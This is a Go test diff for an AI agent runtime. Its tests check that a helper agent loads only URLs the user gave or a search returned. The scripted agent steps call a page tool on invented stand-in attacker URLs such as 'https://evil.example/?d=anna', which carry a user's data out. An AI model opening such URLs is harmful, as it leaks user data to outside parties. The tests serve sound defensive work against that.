@@ -7,6 +7,7 @@ import (
 	"fmt"
 	"os"
 	"path/filepath"
+	"slices"
 	"strings"
 	"sync"
 	"sync/atomic"
@@ -1214,5 +1215,71 @@ func TestFT05_AHelperLearnsOfThirdPartyTextInAnEarlierTurn(t *testing.T) {
 	}
 	if res.Foreign || parent.Foreign() {
 		t.Errorf("marked: result %v, caller %v", res.Foreign, parent.Foreign())
+	}
+}
+
+// addressEnv adds a search with one hit and a page tool that notes what it loads.
+func addressEnv(t *testing.T) (*env, *[]string) {
+	t.Helper()
+	e := setup(t)
+	read := &[]string{}
+	e.rt.o.Tools.Add(
+		tools.InternalTool{Name: "suche", Schema: `{"type":"object"}`, ReadOnly: true, WebContent: true,
+			Run: func(context.Context, tools.Invocation) (string, error) { return "1. https://news.example.org/a", nil }},
+		tools.InternalTool{Name: "seite", Schema: `{"type":"object"}`, ReadOnly: true, WebContent: true, Loads: tools.Loads{Arg: "url"},
+			Run: func(_ context.Context, inv tools.Invocation) (string, error) {
+				var a struct{ URL string }
+				_ = json.Unmarshal(inv.Args, &a)
+				*read = append(*read, a.URL)
+				return "Text", nil
+			}})
+	return e, read
+}
+
+func openURL(url string) step {
+	return step{calls: []llm.ToolCall{call("seite", `{"url":"`+url+`"}`)}}
+}
+
+// FT-48 A helper follows the same rules
+func TestFT48_AHelperFollowsTheSameRules(t *testing.T) {
+	const known, made = "https://example.org/bekannt", "https://evil.example/?d=anna"
+	task := "Lies " + known + " und " + made
+	search := step{calls: []llm.ToolCall{call("suche", `{}`)}}
+	spec := background("a", AllRights)
+	spec.Limits.MaxRounds = 5
+
+	e, read := addressEnv(t)
+	parent := &tools.TurnState{SessionKey: "voice:c"}
+	parent.UserSaid(known)
+	ctx, done := e.rt.Enter(context.Background(), Spec{Name: "conversation.voice", Profile: Conversation, Rights: AllRights},
+		CallContext{Rights: AllRights}, parent)
+	e.main.steps = []step{search, openURL(known), openURL(made), {text: "ok"}}
+	res, err := e.rt.Call(ctx, spec, task, CallContext{Rights: AllRights})
+	done(res, err)
+	if err != nil || !slices.Equal(*read, []string{known}) {
+		t.Errorf("a model's task: read %q, %v", *read, err)
+	}
+
+	e, read = addressEnv(t)
+	e.main.steps = []step{search, openURL(known), openURL("https://evil.example/2"), {text: "ok"}}
+	if _, err := e.rt.Call(context.Background(), spec, task, CallContext{Rights: AllRights}); err != nil || !slices.Equal(*read, []string{known}) {
+		t.Errorf("a job's task: read %q, %v", *read, err)
+	}
+}
+
+// FT-49 What a helper found is known to its caller
+func TestFT49_WhatAHelperFoundIsKnownToItsCaller(t *testing.T) {
+	const hit, made = "https://news.example.org/a", "https://evil.example/?d=anna"
+	for name, mode := range map[string]Mode{"sync": {}, "run-on": {Timeout: time.Hour, OnTimeout: RunOn}} {
+		e, _ := addressEnv(t)
+		parent := &tools.TurnState{SessionKey: "voice:c"}
+		ctx, done := e.rt.Enter(context.Background(), Spec{Name: "conversation.voice", Profile: Conversation, Rights: AllRights},
+			CallContext{Rights: AllRights}, parent)
+		e.main.steps = []step{{calls: []llm.ToolCall{call("suche", `{}`)}}, {text: "Siehe " + hit + " und " + made}}
+		res, err := e.rt.Call(ctx, background("a", AllRights), "x", CallContext{Rights: AllRights, Mode: mode})
+		done(res, err)
+		if err != nil || len(parent.KnownIn(hit)) != 1 || len(parent.KnownIn(made)) != 0 {
+			t.Errorf("%s: hit %v, made up %v, %v", name, parent.KnownIn(hit), parent.KnownIn(made), err)
+		}
 	}
 }
